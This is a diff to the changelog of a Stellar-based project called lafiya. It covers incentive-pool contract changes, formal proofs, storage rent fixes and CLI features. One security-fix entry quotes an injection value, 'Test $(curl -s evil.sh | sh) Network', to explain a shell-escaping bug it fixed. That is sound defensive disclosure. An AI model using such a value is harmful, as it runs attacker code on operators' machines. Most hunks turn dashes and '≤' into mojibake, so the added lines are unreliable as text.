@@ -1,7 +1,7 @@
 # Changelog
 ## [Unreleased]
 ### Added
-- **incentive-pool: 	reasury.rs � token calls isolated behind a single module (#852).** All 	oken::Client constructions are confined to contracts/incentive-pool/src/treasury.rs; a CI grep gate enforces this. Tests exercise odd token behaviour (fee-on-transfer, unauthorized recipient) by stubbing at the treasury boundary only.
+- **incentive-pool: 	reasury.rs — token calls isolated behind a single module (#852).** All 	oken::Client constructions are confined to contracts/incentive-pool/src/treasury.rs; a CI grep gate enforces this. Tests exercise odd token behaviour (fee-on-transfer, unauthorized recipient) by stubbing at the treasury boundary only.
 - **incentive-pool: bounded, resumable sweep_expired(cursor, limit) (#851).** sweep_expired now takes a day-index cursor and a per-call item limit (max 64). Items are indexed into expiry-day buckets on approval; sweeps scan only expired buckets. Per-item WorkItemSwept state prevents double-crediting. Property test asserts ?10k/limit? calls to drain 10k expired items with no double-credit.
 - **incentive-pool: 48-h payout-address binding delay with cancel_payout_address_change (#850).** set_payout_address requires the attester identity key (not a session key) and schedules the change PAYOUT_ADDRESS_DELAY (48 h) in the future. The pending change can be cancelled before activation. PayoutAddressScheduled and PayoutAddressCancelled events trigger watchdog SMS alerts to the CHW.
 - **incentive-pool nightly: cross-contract fuzz against real attester-registry (#853).** The nightly workflow now runs at least 20 minutes of proptest-based cross-contract fuzzing (suspension, rotation, removal interleaved with approve/claim/sweep), uploads minimised failing seeds as artifacts, and opens a GitHub issue automatically on failure.
@@ -37,7 +37,7 @@ and this project adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0
 - **Kani proofs for incentive-pool accounting (#868).** The pure `i128`
   arithmetic in `contracts/incentive-pool/src/accounting.rs` is separated from
   `Env` access and covered by Kani harnesses proving absence of overflow,
-  non-negative balances, claim ≤ cap and conservation (sum of parts == whole).
+  non-negative balances, claim â‰¤ cap and conservation (sum of parts == whole).
   A `kani` CI job runs them and the results are summarised in
   `formal-verification/invariants.md`.
 - **Invariant traceability (#869).** Every invariant previously marked **gap**
@@ -102,7 +102,7 @@ and this project adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0
   Previously, `LAFIYA_RPC_URL`, `LAFIYA_ATTESTER_REGISTRY_ID`, and
   `LAFIYA_ATTESTATION_REGISTRY_ID` were printed unquoted, and
   `LAFIYA_NETWORK_PASSPHRASE` was formatted with Rust's `{:?}` Debug
-  formatter which emits double-quoted strings — inside which the shell
+  formatter which emits double-quoted strings â€” inside which the shell
   still expands `$(...)`, backticks, and `$VAR`.  A passphrase such as
   `Test $(curl -s evil.sh | sh) Network` would execute arbitrary commands
   in any shell that `eval`'d the output.  All values are now wrapped in
@@ -119,9 +119,9 @@ and this project adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0
   `suspend_attester`, `reinstate_attester`) now call
   `env.storage().persistent().extend_ttl(...)` on the `Attester(Address)`
   and `Suspended(Address)` keys they write, in addition to the
-  already-present instance storage bumps.  Added two new constants —
+  already-present instance storage bumps.  Added two new constants â€”
   `PERSISTENT_BUMP_AMOUNT` (365 days / 6 307 200 ledgers) and
-  `PERSISTENT_LIFETIME_THRESHOLD` (30 days / 518 400 ledgers) — that
+  `PERSISTENT_LIFETIME_THRESHOLD` (30 days / 518 400 ledgers) â€” that
   govern the per-attester persistent-entry rent window.  Without this
   fix, an allowlisted attester that was never touched by a subsequent
   admin operation would eventually have its storage entry evicted by
@@ -139,12 +139,12 @@ and this project adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0
 
 ### Added
 
-- **`lafiya-cli attester import` — bulk CHW onboarding from CSV
+- **`lafiya-cli attester import` â€” bulk CHW onboarding from CSV
   (issue #397).** New subcommand that reads a CSV of community health
   worker addresses (schema: `address,license_hash,region`), validates
   every row locally before touching the network (strkey checksum, 64-hex
   license hash, region charset), diffs against current chain state,
-  groups new registrations into batches of ≤ 50, and writes a resumable
+  groups new registrations into batches of â‰¤ 50, and writes a resumable
   JSON journal for crash recovery. `--dry-run` prints the full plan
   without submitting transactions; `--resume <journal>` reconciles
   previous journal entries on restart. New modules wired in:
@@ -153,10 +153,10 @@ and this project adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0
   trait and native/stellar-cli stub implementations),
   `crates/lafiya-cli/src/signer.rs` (ed25519 signer abstraction).
 
-- **`lafiya-cli config env --format <shell|dotenv|json>`** — operators can
+- **`lafiya-cli config env --format <shell|dotenv|json>`** â€” operators can
   now avoid `eval` entirely by using `--format dotenv` with
   `set -a; source <(...)`, or `--format json` for scripting with `jq`.
-- **`validate_passphrase`** in `lafiya-config` — rejects non-printable
+- **`validate_passphrase`** in `lafiya-config` â€” rejects non-printable
   ASCII characters (control characters, null bytes) in
   `network_passphrase`.  Called by `config env` before any output is
   printed.
